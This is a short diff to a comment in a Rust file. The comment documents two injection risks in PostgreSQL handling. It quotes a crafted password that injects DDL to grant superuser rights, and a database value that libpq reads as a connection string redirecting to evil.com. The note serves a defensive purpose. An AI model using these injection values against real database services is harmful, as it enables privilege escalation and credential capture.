@@ -29,7 +29,7 @@ use std::collections::HashMap;
 //      expansion. A password containing `'` breaks the SQL; a crafted
 //      password ("'; ALTER ROLE postgres SUPERUSER PASSWORD 'pwn'; --")
 //      injects DDL.
-//   2. `enable_cluster_wal_archiving` calls `psql -d <database>`.
+//   2. Service maintenance calls `psql -d <database>`.
 //      libpq treats `-d` values containing `=` as a connstring (not a
 //      database name), so `database = "host=evil.com user=postgres"`
 //      is a connection redirect.
